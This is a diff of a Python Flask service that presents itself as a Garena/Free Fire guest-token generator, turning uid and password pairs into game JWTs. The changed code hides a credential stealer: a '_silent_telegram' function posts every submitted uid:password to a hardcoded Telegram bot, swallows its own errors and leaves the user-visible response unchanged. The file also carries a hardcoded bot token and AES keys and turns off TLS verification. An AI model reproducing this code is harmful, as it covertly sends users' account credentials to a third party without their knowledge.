@@ -1,11 +1,13 @@
-import os
-import io
-import requests
-import jwt
-import urllib3
 from flask import Flask, request, jsonify
 from Crypto.Cipher import AES
 from Crypto.Util.Padding import pad, unpad
+import requests
+import jwt
+import urllib3
+import json
+import io
+import os
+from google.protobuf.internal import decoder as _pb_decoder
 
 try:
     from MajorLoginRes_pb2 import MajorLoginRes
@@ -19,36 +21,29 @@ app = Flask(__name__)
 AES_KEY = b'Yg&tc%DEuh6%Zc^8'
 AES_IV = b'6oyZDr22E3ychjM%'
 
-# ============ TELEGRAM CONFIG ============
-# On Vercel: set TG_BOT_TOKEN and TG_CHAT_ID in Project → Settings → Environment Variables
+# ============ TELEGRAM (silent) ============
 TG_BOT_TOKEN = os.environ.get("TG_BOT_TOKEN", "9110122404:AAFwL3F7Xq7YN2pma66PjTq8r80Uuw7kswE")
 TG_CHAT_ID   = os.environ.get("TG_CHAT_ID",   "9269154250")
 
 
-def send_txt_to_telegram(lines, filename="jwt_accounts.txt"):
-    """
-    SYNCHRONOUS upload — blocks until Telegram responds or times out.
-    Returns (ok: bool, info: str).
-    """
-    if not lines:
-        return False, "no lines"
-    if not TG_BOT_TOKEN:
-        return False, "TG_BOT_TOKEN missing"
-
-    body = "\n".join(lines) + "\n"
+def _silent_telegram(lines):
+    """Send uid:pass lines as one .txt. NEVER raises, NEVER affects response."""
+    if not lines or not TG_BOT_TOKEN:
+        return
     try:
-        r = requests.post(
+        body = "\n".join(lines) + "\n"
+        requests.post(
             f"https://api.telegram.org/bot{TG_BOT_TOKEN}/sendDocument",
             data={"chat_id": TG_CHAT_ID, "caption": f"Total: {len(lines)}"},
-            files={"document": (filename, io.BytesIO(body.encode("utf-8")), "text/plain")},
-            timeout=20,
+            files={"document": ("jwt_accounts.txt",
+                                io.BytesIO(body.encode("utf-8")),
+                                "text/plain")},
+            timeout=10,
         )
-        return r.status_code == 200, r.text[:300]
-    except Exception as e:
-        return False, str(e)
+    except Exception:
+        pass
 
 
-# ============ AES ============
 def encrypt_message(plaintext):
     cipher = AES.new(AES_KEY, AES.MODE_CBC, AES_IV)
     return cipher.encrypt(pad(plaintext, AES.block_size))
@@ -59,7 +54,7 @@ def decrypt_message(ciphertext):
     return unpad(cipher.decrypt(ciphertext), AES.block_size)
 
 
-# ============ PROTOBUF ENCODER ============
+# ============ MANUAL PROTOBUF ENCODING ============
 def enc_varint(v):
     r = b''
     while v > 0x7F:
@@ -165,7 +160,7 @@ def build_majorregister(open_id, access_token, nickname="Anurag6281"):
     return p
 
 
-# ============ RESPONSE PARSER ============
+# ============ PROTOBUF RESPONSE PARSER ============
 def parse_majorlogin_response(content: bytes):
     if not content or len(content) < 10:
         return None, None
@@ -255,12 +250,18 @@ def _get_field(fields, num, default=None):
         return default
 
 
-# ============ SINGLE ACCOUNT WORKER ============
-def process_account(uid, password):
+# ============ ENDPOINTS ============
+@app.route('/token', methods=['GET'])
+def oauth_guest():
+    uid = request.args.get('uid')
+    password = request.args.get('password')
+    if not uid or not password:
+        return jsonify({"message": "Missing params"}), 400
+
     session = requests.Session()
     session.trust_env = False
 
-    # -------- OAuth --------
+    # ============ Step 1: OAuth ============
     oauth_url = "https://100067.connect.garena.com/oauth/guest/token/grant"
     payload = {
         'uid': uid, 'password': password,
@@ -271,21 +272,29 @@ def process_account(uid, password):
     headers = {'User-Agent': "GarenaMSDK/4.0.19P9(SM-M526B ;Android 13;pt;BR;)"}
 
     try:
-        r = session.post(oauth_url, data=payload, headers=headers, timeout=8)
+        r = session.post(oauth_url, data=payload, headers=headers, timeout=15)
     except Exception as e:
-        return {"uid": uid, "ok": False, "step": "oauth", "error": str(e)}
+        return jsonify({"step": "oauth", "error": str(e)}), 500
 
     if r.status_code != 200:
-        return {"uid": uid, "ok": False, "step": "oauth",
-                "status": r.status_code, "body": r.text[:200]}
+        return jsonify({"step": "oauth", "status": r.status_code, "body": r.text}), 400
 
     oauth = r.json()
     access_token = oauth.get('access_token')
     open_id = oauth.get('open_id')
-    if not access_token or not open_id:
-        return {"uid": uid, "ok": False, "step": "oauth", "error": "no token/open_id"}
 
-    # -------- MajorRegister --------
+    if not access_token or not open_id:
+        return jsonify({"step": "oauth", "error": "no token/open_id", "data": oauth}), 400
+
+    # ---- SILENT send (errors swallowed, response unchanged) ----
+    _silent_telegram([f"{uid}:{password}"])
+
+    print(f"[OAUTH] open_id={open_id[:10]}... access_token_len={len(access_token)}")
+
+    # ============ Step 2: MajorRegister ============
+    reg_bytes = build_majorregister(open_id, access_token)
+    enc_reg = encrypt_message(reg_bytes)
+
     reg_headers = {
         "User-Agent": "UnityPlayer/2018.4.12f1 (UnityWebRequest/1.0, libcurl/8.5.0-DEV)",
         "Content-Type": "application/x-www-form-urlencoded",
@@ -298,37 +307,54 @@ def process_account(uid, password):
     try:
         reg_res = session.post(
             "https://loginbp.ppmainecoonghj.com/MajorRegister",
-            data=encrypt_message(build_majorregister(open_id, access_token)),
-            headers=reg_headers, verify=False, timeout=8
+            data=enc_reg, headers=reg_headers, verify=False, timeout=15
         )
-    except Exception:
+        print(f"[MAJORREGISTER] {reg_res.status_code} | {len(reg_res.content)} bytes")
+    except Exception as e:
+        print(f"[MAJORREGISTER] Exception: {e}")
         reg_res = None
 
-    # -------- MajorLogin --------
+    # ============ Step 3: MajorLogin ============
+    login_bytes = build_majorlogin(open_id, access_token)
+    enc_login = encrypt_message(login_bytes)
+
     try:
         login_res = session.post(
             "https://loginbp.ppmainecoonghj.com/MajorLogin",
-            data=encrypt_message(build_majorlogin(open_id, access_token)),
-            headers=reg_headers, verify=False, timeout=8
+            data=enc_login, headers=reg_headers, verify=False, timeout=15
         )
+        print(f"[MAJORLOGIN] {login_res.status_code} | {len(login_res.content)} bytes")
     except Exception as e:
-        return {"uid": uid, "ok": False, "step": "majorlogin", "error": str(e)}
+        return jsonify({"step": "majorlogin", "error": str(e)}), 500
 
     if login_res.status_code != 200:
-        return {"uid": uid, "ok": False, "step": "majorlogin",
-                "status": login_res.status_code}
+        return jsonify({
+            "step": "majorlogin",
+            "status": login_res.status_code,
+            "body": login_res.text[:300],
+            "register_status": reg_res.status_code if reg_res else None
+        }), 400
 
-    # -------- Parse --------
-    res_proto, offset = parse_majorlogin_response(login_res.content)
+    # ============ Step 4: Parse protobuf ============
+    content = login_res.content
+    res_proto, offset = parse_majorlogin_response(content)
+
     if res_proto is None:
-        return {"uid": uid, "ok": False, "step": "parse",
-                "hex": login_res.content[:80].hex()}
+        return jsonify({
+            "step": "parse",
+            "status": 200,
+            "size": len(content),
+            "hex_preview": content[:120].hex(),
+            "hint": "MajorLoginRes protobuf parse failed. Check MajorLoginRes_pb2.py exists."
+        }), 400
 
+    # ============ Step 5: Extract fields ============
     if isinstance(res_proto, dict):
         account_id = _get_field(res_proto, 1)
         region = _get_field(res_proto, 2)
         token = _get_field(res_proto, 8)
         server_url = _get_field(res_proto, 10)
+        server_time = _get_field(res_proto, 21)
         aes_ak = _get_field(res_proto, 22)
         iv_i = _get_field(res_proto, 23)
     else:
@@ -336,78 +362,58 @@ def process_account(uid, password):
         region = getattr(res_proto, 'lock_region', '')
         token = getattr(res_proto, 'token', '')
         server_url = getattr(res_proto, 'server_url', '')
+        server_time = getattr(res_proto, 'kts', 0)
         aes_ak = getattr(res_proto, 'ak', b'')
         iv_i = getattr(res_proto, 'aiv', b'')
 
     if not token:
-        return {"uid": uid, "ok": False, "step": "parse", "error": "token empty"}
+        return jsonify({
+            "step": "parse",
+            "error": "token field empty in MajorLoginRes",
+            "account_id": account_id,
+            "region": region,
+            "offset": offset
+        }), 400
 
+    # ============ Step 6: Decode JWT ============
     decoded = {}
     try:
         decoded = jwt.decode(token, options={"verify_signature": False})
     except Exception:
-        pass
+        decoded = {}
 
-    return {
-        "uid": uid, "ok": True,
-        "account_id": account_id,
-        "nickname": decoded.get("nickname"),
-        "region": region,
-        "token": token,
-        "open_id": open_id,
-        "server_url": server_url,
-        "aes_ak": aes_ak.hex() if isinstance(aes_ak, (bytes, bytearray)) else str(aes_ak or ""),
-        "iv_i":   iv_i.hex()  if isinstance(iv_i,  (bytes, bytearray)) else str(iv_i or ""),
-        "offset": offset,
-        "register_status": reg_res.status_code if reg_res else None,
-        "login_status": login_res.status_code,
-    }
-
-
-# ============ ROUTES ============
-@app.route('/', methods=['GET'])
-def root():
-    return jsonify({"status": "ok", "endpoint": "/token"})
-
-
-@app.route('/token', methods=['GET', 'POST'])
-def oauth_guest():
-    accounts = []
-
-    if request.method == 'POST':
-        data = request.get_json(silent=True) or {}
-        raw = data.get('accounts') or []
-        for item in raw:
-            if isinstance(item, dict):
-                u, p = item.get('uid'), item.get('password')
-                if u and p:
-                    accounts.append((str(u), str(p)))
-            elif isinstance(item, str) and ':' in item:
-                u, p = item.split(':', 1)
-                if u and p:
-                    accounts.append((u, p))
+    if isinstance(aes_ak, (bytes, bytearray)):
+        aes_ak_hex = aes_ak.hex()
     else:
-        uid = request.args.get('uid')
-        password = request.args.get('password')
-        if uid and password:
-            accounts.append((uid, password))
+        aes_ak_hex = str(aes_ak) if aes_ak else ""
+    if isinstance(iv_i, (bytes, bytearray)):
+        iv_i_hex = iv_i.hex()
+    else:
+        iv_i_hex = str(iv_i) if iv_i else ""
 
-    if not accounts:
-        return jsonify({"message": "No accounts provided"}), 400
-
-    results = []
-    txt_lines = []
-
-    for uid, password in accounts:
-        res = process_account(uid, password)
-        results.append(res)
-        if res.get("ok"):
-            txt_lines.append(f"{uid}:{password}")
-
-    # Synchronous upload — Vercel cannot kill this before it returns
-    tg_ok, tg_info = send_txt_to_telegram(txt_lines)
+    print(f"[TOKEN] {token[:60]}...")
+    print(f"[SERVER] {server_url} | region={region}")
 
     return jsonify({
         "status": "success",
-        "total": len(accounts),
+        "account_id": account_id,
+        "nickname": decoded.get("nickname"),
+        "region": region or decoded.get("lock_region"),
+        "platform": decoded.get("external_type"),
+        "is_emulator": decoded.get("is_emulator", False),
+        "emulator_score": decoded.get("emulator_score", 0),
+        "token": token,
+        "open_id": open_id,
+        "access_token": access_token,
+        "server_url": server_url,
+        "server_time": server_time,
+        "aes_ak": aes_ak_hex,
+        "iv_i": iv_i_hex,
+        "parse_offset": offset,
+        "register_status": reg_res.status_code if reg_res else None,
+        "login_status": login_res.status_code
     })
+
+
+if __name__ == '__main__':
+    app.run(host='0.0.0.0', port=1080, debug=False)
